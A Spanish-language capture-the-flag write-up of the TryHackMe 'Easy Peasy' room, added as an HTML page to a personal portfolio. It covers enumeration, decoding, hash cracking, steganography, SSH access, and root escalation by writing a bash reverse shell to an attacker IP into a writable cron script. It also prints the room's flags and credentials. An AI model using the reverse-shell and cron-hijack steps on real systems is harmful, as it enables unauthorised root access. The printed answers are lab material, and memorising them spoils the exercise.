@@ -1,0 +1,445 @@
+<!DOCTYPE html>
+
+<!--
+  portfolYOU Jekyll theme by yousinix
+  Free for personal and commercial use under the MIT license
+  https://github.com/yousinix/portfolYOU
+-->
+
+<html lang="en" class="h-100">
+
+<head>
+
+  
+  
+  
+
+  
+
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <meta property="og:type" content="website">
+  <meta property="og:title" content="Easy Peasy - TryHackMe">
+  <meta property="og:description" content="Cybersecurity Researcher, Pentester and Developer.">
+  <meta property="og:image" content="/assets/images/profile.png">
+
+  <title>Easy Peasy - TryHackMe</title>
+  <meta name="description" content="Cybersecurity Researcher, Pentester and Developer.">
+
+  <link rel="shortcut icon" type="image/x-icon" href="/assets/favicon.ico">
+
+  <!-- Theme style -->
+  <script src="/assets/js/theme.js"></script>
+
+  <!-- Font Awesome CDN -->
+  <link rel="stylesheet" href="https://use.fontawesome.com/releases/v5.15.4/css/all.css">
+
+  <!-- Bootstrap CSS CDN -->
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@4.6.0/dist/css/bootstrap.min.css">
+
+  <!-- Animate CSS CDN -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.7.0/animate.css">
+
+  <!-- Custom CSS -->
+  <link rel="stylesheet" href="/assets/css/style.css">
+
+</head>
+
+
+<body class="h-100 d-flex flex-column">
+
+  <main class="flex-shrink-0 container mt-5">
+    <nav class="navbar navbar-expand-lg navbar-themed">
+
+  <a class="navbar-brand" href="/"><h5><b>Dryke</b></h5></a>
+
+  <button class="navbar-toggler" type="button" data-toggle="collapse" data-target="#navbarNavAltMarkup" aria-controls="navbarNavAltMarkup" aria-expanded="false" aria-label="Toggle navigation">
+    <i class="fas fa-1x fa-bars text-themed"></i>
+  </button>
+
+  <div class="collapse navbar-collapse" id="navbarNavAltMarkup">
+    <div class="navbar-nav ml-auto"><a class="nav-item nav-link active" href="/writeups/">Writeups</a>
+
+      <a class="nav-item nav-link " href="/about/">About Me</a>
+
+      
+
+      <a class="nav-item nav-link" href="https://github.com/dryke48" target="_blank">
+        <i class="fab fa-github"></i>
+      </a>
+
+      <span id="theme-toggler" class="nav-item nav-link" role="button" onclick="toggleTheme()"></span>
+    </div>
+  </div>
+
+</nav>
+
+    <div class="col-lg-10 mx-auto mt-5 markdown-body">
+  <div class="writeup-header mb-4">
+
+  <h1>Easy Peasy - TryHackMe</h1>
+
+  
+    <p class="text-muted">
+      <i class="far fa-calendar"></i>
+      08/04/2026
+    </p>
+  
+
+  
+    <div class="mb-2">
+      
+        <span class="badge bg-primary">
+          TryHackMe
+        </span>
+      
+    </div>
+  
+
+  
+    <div class="mb-3">
+      
+        <span class="badge bg-secondary">
+          Linux
+        </span>
+      
+        <span class="badge bg-secondary">
+          Encoding
+        </span>
+      
+        <span class="badge bg-secondary">
+          Steganography
+        </span>
+      
+        <span class="badge bg-secondary">
+          Hash Cracking
+        </span>
+      
+        <span class="badge bg-secondary">
+          SSH
+        </span>
+      
+        <span class="badge bg-secondary">
+          Cron Jobs
+        </span>
+      
+    </div>
+  
+
+</div>
+
+<div class="writeup-content">
+  <p><img src="/assets/images/thm-writeup-easypeasy/easypeasy_logo.png" alt="Logo Máquina Kenobi" /></p>
+
+<p>Para resolver Easy Peasy realizamos un reconocimiento inicial identificando servicios HTTP y SSH en puertos no convencionales. Durante la enumeración web se descubrieron múltiples rutas ocultas que contenían información codificada en diferentes formatos. Tras decodificarla y aplicar técnicas como <strong><em>esteganografía</em></strong>, se obtuvieron credenciales válidas para acceder por SSH. Finalmente, se escalaron privilegios aprovechando una tarea <code class="language-plaintext highlighter-rouge">cron</code> mal configurada que permitía ejecutar comandos como <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<h2 id="reconocimiento">Reconocimiento</h2>
+
+<p>Primero, realizamos un escaneo con Nmap para descubrir los puertos y servicios que están expuestos en la máquina.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nmap <span class="nt">-p-</span> <span class="nt">--open</span> <span class="nt">-sVC</span> <span class="nt">--min-rate</span> 5000 <span class="nt">-n</span> <span class="nt">-Pn</span> &lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/scanPorts.png" alt="Escaneo puertos Nmap" /></p>
+
+<p>Como podemos ver, nos ha reportado varios puertos abiertos: el puerto 80 servidor <strong><em>Nginx</em></strong>, el puerto 6498 <strong><em>SSH</em></strong> y el puerto 65524 servidor <strong><em>Apache</em></strong>.</p>
+
+<h2 id="enumeración">Enumeración</h2>
+
+<p>Una vez hemos comprobado qué puertos están abiertos y que se está ejecutando en ellos, vamos a indagar más.</p>
+
+<p>Primero, está el puerto 80 servidor Nginx al que accederemos mediante el navegador. Nos muestra una página por defecto de Nginx.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/accesoServerNginx.png" alt="Acceso servidor Nginx" /></p>
+
+<p>Para descubrir más sobre el sitio web, vamos a hacer descubrimientos de directorios/archivos en el servidor. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/ <span class="nt">-x</span> txt,php,html <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/gobusterNginx1.png" alt="Gobuster servidor Nginx 1" /></p>
+
+<p>Nos ha reportado tanto el archivo <code class="language-plaintext highlighter-rouge">robots.txt</code> (no contiene nada importante) como un directorio llamado <code class="language-plaintext highlighter-rouge">/hidden</code> al que si accedemos podemos ver una imagen de un lugar abandonado.</p>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/directorioHidden.png" alt="Directorio Hidden" /></p>
+
+<p>Vamos a seguir descubriendo más directorios/archivos ya que en este lugar no contiene nada más.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;/hidden/ <span class="nt">-x</span> txt,php,html <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/gobusterNginx2.png" alt="Gobuster servidor Nginx 2" /></p>
+
+<p>Nos ha reportado un nuevo directorio llamado <code class="language-plaintext highlighter-rouge">/hidden/whatever</code> al que si accedemos podemos ver otra imagen de un paisaje.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;/hidden/whatever
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/directorioWhatever.png" alt="Directorio Whatever" /></p>
+
+<p>Si accedemos al código fuente de dicho sitio web, podemos ver una cadena codificado en <code class="language-plaintext highlighter-rouge">base64</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ZmxhZ3tmMXJzN19mbDRnfQ==
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/cadenaBase64.png" alt="Cadena Base64" /></p>
+
+<p>Para decodificarlo, vamos a utilizar la herramienta llamada <code class="language-plaintext highlighter-rouge">Cyberchef</code>, donde le proporcionamos la cadena y especificamos que es un <code class="language-plaintext highlighter-rouge">base64</code>. Como podemos ver, nos ha dado la primera flag que nos pide.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>flag{f1rs7_fl4g}
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/cadenaDecodificada.png" alt="Cadena Decodificada" /></p>
+
+<p>Después, el puerto 6498 SSH es un protocolo que nos permite entablar una conexión remota con la máquina víctima proporcionándonos una shell, pero no podemos acceder ya que necesitamos credenciales válidas.</p>
+
+<p>Por último, el puerto 65524 servidor Apache al que accederemos mediante el navegador. Nos muestra una página por defecto de Apache.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;:65524/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/accesoServerApache.png" alt="Acceso servidor Apache" /></p>
+
+<p>Para descubrir más sobre el sitio web, vamos a hacer descubrimientos de directorios/archivos en el servidor Apache. Para ello, utilizaremos la herramienta Gobuster que nos reportará que directorios válidos podemos acceder.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gobuster <span class="nb">dir</span> <span class="nt">-w</span> /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt <span class="nt">-u</span> http://&lt;IP victima&gt;:65524/ <span class="nt">-x</span> txt,php,html <span class="nt">-t</span> 100 <span class="nt">-r</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/gobusterApache.png" alt="Gobuster servidor Apache" /></p>
+
+<p>Nos ha descubierto solo el archivo <code class="language-plaintext highlighter-rouge">/robots.txt</code>, al que si accedemos podemos ver que contiene una cadena hasheada en <code class="language-plaintext highlighter-rouge">MD5</code> y que es utilizado en la cabecera <code class="language-plaintext highlighter-rouge">User-Agent</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;:65524/robots.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/robotsArchivoApache.png" alt="Robots Archivo Apache" /></p>
+
+<p>Primero, intentamos descifrar el hash MD5 (<code class="language-plaintext highlighter-rouge">a18672860d0510e5ab6699730763b250</code>) mediante herramientas web, como <code class="language-plaintext highlighter-rouge">md5hashing.net</code>. Al descifrarlo, nos ha reportado la siguiente flag.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>flag{1m_s3c0nd_fl4g}
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/hashMD5Descifrado.png" alt="Hash MD5 Descifrado" /></p>
+
+<p>Solo nos queda un paso por comprobar, el hash MD5 se está utilizando en la cabecera <code class="language-plaintext highlighter-rouge">User-Agent</code>. Vamos a comprobar si al hacer una petición proporcionando dicho <code class="language-plaintext highlighter-rouge">User-Agent</code>, nos muestra otro contenido en la página.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>curl <span class="nt">-A</span> a18672860d0510e5ab6699730763b250 http://&lt;IP victima&gt;:65524/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/curlUserAgent.png" alt="Curl User Agent" /></p>
+
+<p>Analizando la página, podemos ver que nos ha dado otra cadena codificada en el código.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ba....:ObsJmP173N2X6dOrAgEAL0Vu
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/hashCodigoCurl.png" alt="Hash Codigo Curl" /></p>
+
+<p>Antes de seguir, si accedemos otra vez al servidor Apache, podemos ver que nos muestra otra de las flag que necesitamos en el contenido (<code class="language-plaintext highlighter-rouge">flag{9fdafbd64c47471a8f54cd3fc64cd312}</code>).</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;:65524/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/flagPaginaApache.png" alt="Flag Página Apache" /></p>
+
+<p>Ahora, vamos a intentar descifrar dicha cadena codificada con la herramienta <code class="language-plaintext highlighter-rouge">CyberChef</code>. Llegamos a la conclusión de que es una cadena codificada en <code class="language-plaintext highlighter-rouge">base62</code>, y al introducirla nos ha dado una posible ruta (<code class="language-plaintext highlighter-rouge">/n0th1ng3ls3m4tt3r</code>) para acceder en el sitio web.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>https://gchq.github.io/CyberChef/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/cyberchefHashBase62.png" alt="CyberChef Hash Base62" /></p>
+
+<p>Al acceder a dicho directorio del sitio web, podemos ver que se trata de una página que en su contenido muestra tanto una imagen como otra cadena hasheada (<code class="language-plaintext highlighter-rouge">940d71e8655ac41efb5f8ab850668505b86dd64186a66e57d1483e7f5fe6fd81</code>).</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>http://&lt;IP victima&gt;:65524/n0th1ng3ls3m4tt3r
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/directorio_n0th1ng3ls3m4tt3r_Apache.png" alt="Directorio n0th1ng3ls3m4tt3r Apache" /></p>
+
+<p>Vamos a descifrar dicha cadena. Para ello, vamos a guardar la cadena en un archivo llamado <code class="language-plaintext highlighter-rouge">hash</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>nano <span class="nb">hash</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/guardarHash.png" alt="Guardar Hash" /></p>
+
+<p>Luego, vamos a identificar el algoritmo que se ha utilizado en dicha cadena con la herramienta <code class="language-plaintext highlighter-rouge">hashid</code>. Nos ha reportado varios algoritmos posibles, como <code class="language-plaintext highlighter-rouge">SHA-256, Haval-256, GOST</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>hashid <span class="nb">hash</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/hashidHash.png" alt="Hashid Hash" /></p>
+
+<p>Vamos a descifrar dicha cadena con el diccionario que nos han proporcionado (<code class="language-plaintext highlighter-rouge">easypeasy_1596838725703.txt</code>) y la herramienta <code class="language-plaintext highlighter-rouge">john-the-ripper</code>. Intentando descifrar la cadena con los algoritmos que nos proporcionó la herramienta anterior, nos ha dado resultado con el algoritmo <code class="language-plaintext highlighter-rouge">GOST</code> y nos reportó que la cadena descifrada es <code class="language-plaintext highlighter-rouge">mypasswordforthatjob</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>john <span class="nt">-w</span><span class="o">=</span>easypeasy_1596838725703.txt <span class="nt">--format</span><span class="o">=</span>gost <span class="nb">hash</span>
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/descifrarHash.png" alt="Descifrar Hash" /></p>
+
+<p>Por último, vamos a obtener dicha imagen del directorio <code class="language-plaintext highlighter-rouge">/n0th1ng3ls3m4tt3r</code> para poder analizarla más tarde.</p>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/descargaImagenDirectorio.png" alt="Descarga Imagen Directorio" /></p>
+
+<p>Una vez hemos obtenido dicha imagen, analizandola podemos recuperar un archivo dentro de la imagen, esta técnica se le llama <strong><em>Esteganografía</em></strong> (ocultar mensajes o información confidencial dentro de otros archivos). Utilizamos la siguiente herramienta llamada <code class="language-plaintext highlighter-rouge">steghide</code> para extraer dicho archivo dentro de la imagen y le proporcionamos el salvoconducta <code class="language-plaintext highlighter-rouge">mypasswordforthatjob</code> que hemos obtenido anteriormente.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>steghide extract <span class="nt">-sf</span> binarycodepixabay.jpg
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/steghideImagen.png" alt="Steghide Imagen" /></p>
+
+<p>Ahora, vamos mirar el contenido de dicho archivo extraido (<code class="language-plaintext highlighter-rouge">secrettext.txt</code>).</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat </span>secrettext.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/archivoSecret.png" alt="Archivo Secret" /></p>
+
+<p>Como podemos ver, nos muestra el username <code class="language-plaintext highlighter-rouge">boring</code> y la password nos la muestra codificado en binario. Para ello, vamos a decodificarlo con la herramienta <code class="language-plaintext highlighter-rouge">CyberChef</code> dicho binario.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>https://gchq.github.io/CyberChef/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/cyberchefBinario.png" alt="CyberChef Binario" /></p>
+
+<p>La herramienta <code class="language-plaintext highlighter-rouge">CyberChef</code> nos ha reportado la password del usuario <code class="language-plaintext highlighter-rouge">boring</code>. Ahora tenemos unas posibles credenciales para poder acceder a la máquina víctima: <code class="language-plaintext highlighter-rouge">boring:iconvertedmypasswordtobinary</code>.</p>
+
+<h2 id="explotación">Explotación</h2>
+
+<p>Teniendo todos los datos que hemos enumerado en la fase anterior, vamos a acceder con las credenciales obtenidas (<code class="language-plaintext highlighter-rouge">boring:iconvertedmypasswordtobinary</code>) mediante el servicio SSH.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>ssh boring@&lt;IP victima&gt;
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/boringSSH.png" alt="Boring SSH" /></p>
+
+<p>Con esto hemos ganado acceso a la máquina víctima con el usuario <code class="language-plaintext highlighter-rouge">boring</code>, y podemos acceder a la flag de usuario que se encuentra en el directorio <code class="language-plaintext highlighter-rouge">boring/user.txt</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>synt{a0jvgf33zfa0ez4y}
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/flagErroneaUsuario.png" alt="Flag Erronea Usuario" /></p>
+
+<p>Nos dice que esa es la flag pero los caracteres de la cadena están rotados. Esta técnica es un tipo de algoritmo de cifrado, el más conocido es el <code class="language-plaintext highlighter-rouge">ROT13</code>. Para ello, vamos a descifrarlo con la herramienta <code class="language-plaintext highlighter-rouge">CyberChef</code>.</p>
+
+<div class="language-plaintext highlighter-rouge"><div class="highlight"><pre class="highlight"><code>https://gchq.github.io/CyberChef/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/cyberchefROT13.png" alt="CyberChef ROT13" /></p>
+
+<p>Con dicha herramienta nos ha devuelto la cadena correctamente, dandonos la flag de usuario (<code class="language-plaintext highlighter-rouge">flag{n0wits33msn0rm4l}</code>).</p>
+
+<h2 id="post-explotación">Post-explotación</h2>
+
+<p>Ahora que tenemos acceso al equipo víctima, solo debemos de elevar nuestros privilegios al usuario <code class="language-plaintext highlighter-rouge">root</code>, ya que el usuario <strong><em>boring</em></strong> no tiene permisos.</p>
+
+<p>Si analizamos la máquina, podemos ver que se ha creado una tarea del usuario <code class="language-plaintext highlighter-rouge">root</code> que ejecuta <code class="language-plaintext highlighter-rouge">cd /var/www/ &amp;&amp; sudo bash .mysecretcronjob.sh</code> cada minuto.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">cat</span> /etc/crontab
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/archivoCrontab.png" alt="Archivo Crontab" /></p>
+
+<p>Comprobamos dicho ejecutable que se encuentra en la ruta <code class="language-plaintext highlighter-rouge">/var/www/.mysecretcronjob.sh</code>. Como podemos ver, tenemos permisos en dicho ejecutable ya que el usuario <code class="language-plaintext highlighter-rouge">boring</code> es el propietario.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">ls</span> <span class="nt">-la</span> /var/www/
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/permisosEjecutable.png" alt="Permisos Ejecutable" /></p>
+
+<p>Modificamos el ejecutable para que nos entable una reverse shell, mediante bash, hacia nuestra máquina atacante.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">echo</span> <span class="s2">"bash -i &gt;&amp; /dev/tcp/192.168.128.181/4444 0&gt;&amp;1"</span> <span class="o">&gt;</span> /var/www/.mysecretcronjob.sh
+
+<span class="nb">cat</span> /var/www/.mysecretcronjob.sh
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/bashReverseShell.png" alt="Bash Reverse Shell" /></p>
+
+<p>Ahora, nos ponemos en escucha en dicho puerto <code class="language-plaintext highlighter-rouge">4444</code> con la herramienta <code class="language-plaintext highlighter-rouge">netcat</code>. Esto nos entablará la reverse shell que hemos configurado y nos abrirá dicha shell con el usuario <code class="language-plaintext highlighter-rouge">root</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>rlwrap nc <span class="nt">-lvnp</span> 4444
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/netcatReverseShell.png" alt="Netcat Reverse Shell" /></p>
+
+<p>Por último, podemos acceder a la flag de root (<code class="language-plaintext highlighter-rouge">flag{63a9f0ea7bb98050796b649e85481845}</code>) en el directorio <code class="language-plaintext highlighter-rouge">/root/.root.txt</code>.</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">ls</span> <span class="nt">-la</span> /root
+
+<span class="nb">cat</span> /root/.root.txt
+</code></pre></div></div>
+
+<p><img src="/assets/images/thm-writeup-easypeasy/FlagRoot.png" alt="Flag Root" /></p>
+
+<h2 id="conclusión">Conclusión</h2>
+
+<p>En esta máquina se identificaron varios servicios expuestos, destacando servidores web en puertos no convencionales y un servicio SSH. Durante la enumeración se descubrieron múltiples rutas ocultas que contenían información codificada en distintos formatos, lo que permitió obtener credenciales válidas mediante técnicas de decodificación y esteganografía.</p>
+
+<p>Una vez dentro del sistema mediante SSH, se identificó una tarea <code class="language-plaintext highlighter-rouge">cron</code> ejecutada como <code class="language-plaintext highlighter-rouge">root</code> que apuntaba a un script modificable por el usuario, lo que permitió inyectar una reverse shell y escalar privilegios hasta <code class="language-plaintext highlighter-rouge">root</code>, logrando el control total de la máquina.</p>
+
+</div>
+
+</div>
+  </main>
+  <footer class="mt-auto py-3 text-center">
+
+  <small class="text-muted mb-2">
+    <i class="fas fa-code"></i> with <i class="fas fa-heart"></i>
+    by <strong>Dryke</strong>
+  </small>
+
+  <div class="container-fluid justify-content-center"><a class="social mx-1"  href="mailto:sergiogonzaleznoria48@gmail.com"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#db4437'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fas fa-envelope fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.github.com/dryke48"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#333333'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-github fa-1x"></i>
+    </a><a class="social mx-1"  href="https://www.linkedin.com/in/sergio-gonzalez-noria"
+       style="color: #6c757d"
+       onMouseOver="this.style.color='#007bb5'"
+       onMouseOut="this.style.color='#6c757d'">
+      <i class="fab fa-linkedin-in fa-1x"></i>
+    </a>
+
+</div><small id="attribution">
+    theme <a href="https://github.com/yousinix/portfolYOU">portfolYOU</a>
+  </small>
+
+</footer>
+
+  
+  <!-- GitHub Buttons -->
+<script async defer src="https://buttons.github.io/buttons.js"></script>
+
+<!-- jQuery CDN -->
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.3.1/jquery.min.js"></script>
+
+<!-- Popper.js CDN -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/popper.js/1.14.6/umd/popper.min.js"></script>
+
+<!-- Bootstrap JS CDN -->
+<script src="https://stackpath.bootstrapcdn.com/bootstrap/4.3.1/js/bootstrap.min.js"></script>
+
+<!-- wow.js CDN & Activation -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/wow/1.1.2/wow.js"></script>
+<script> new WOW().init(); </script>
+
+<!-- Initialize all tooltips -->
+<script>
+$(function () {
+    $('[data-toggle="tooltip"]').tooltip()
+})
+</script>
+</body>
+
+</html>
